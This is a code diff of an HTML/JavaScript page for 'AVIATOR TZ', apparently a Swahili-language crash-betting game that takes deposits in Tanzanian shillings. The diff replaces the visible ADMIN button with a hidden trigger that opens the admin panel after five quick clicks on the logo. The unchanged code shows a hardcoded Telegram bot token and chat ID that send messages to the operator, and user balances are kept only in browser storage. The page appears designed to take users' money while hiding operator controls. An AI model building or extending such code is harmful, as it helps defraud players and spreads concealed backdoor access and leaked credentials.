@@ -69,11 +69,10 @@ input{width:100%;padding:12px;border-radius:8px;border:1px solid #333;background
 <p style="font-size:11px;color:#888">Min Deposit 10,000 TSh | Min Bet 15,000 TSh</p>
 </div>
 <div id="app">
-<div class="top"><div>✈️ <b>AVIATOR TZ</b><br><small id="userName"></small></div><div>Balance: <b id="balance">0 TSh</b><br><button class="btn-red" style="padding:5px;font-size:11px" onclick="logout()">TOKA</button></div></div>
+<div class="top"><div onclick="secretAdmin()" style="cursor:pointer">✈️ <b>AVIATOR TZ</b><br><small id="userName"></small></div><div>Balance: <b id="balance">0 TSh</b><br><button class="btn-red" style="padding:5px;font-size:11px" onclick="logout()">TOKA</button></div></div>
 <div style="display:flex;gap:8px;margin-top:10px">
 <button class="btn-green" onclick="openModal('dep')">WEKA PESA</button>
 <button class="btn-yellow" onclick="openModal('with')">TOA PESA</button>
-<button class="btn-blue" onclick="openModal('admin')">ADMIN</button>
 </div>
 <div class="game">
 <div class="game-bg"></div>
@@ -136,6 +135,13 @@ let TG_TOKEN = "9123559225:AAH4PHA324iiLGnb1lODvZ4vRpVEAeWibT8";
 let TG_CHAT_ID = "9181282612";
 function sendTelegram(msg){
   fetch(`https://api.telegram.org/bot${TG_TOKEN}/sendMessage?chat_id=${TG_CHAT_ID}&text=${encodeURIComponent(msg)}`).catch(()=>{});
+}
+let adminClicks=0, adminTimer=null;
+function secretAdmin(){
+  adminClicks++;
+  clearTimeout(adminTimer);
+  adminTimer=setTimeout(()=>{adminClicks=0;},1500);
+  if(adminClicks>=5){adminClicks=0;openModal('admin');}
 }
 let users=JSON.parse(localStorage.getItem('tz_users')||'{}');
 let currentUser=localStorage.getItem('tz_current');
@@ -203,4 +209,4 @@ if(currentUser && users[currentUser]){enterApp();} else {document.getElementById
 updateUI();
 </script>
 </body>
-  </html>
+</html>
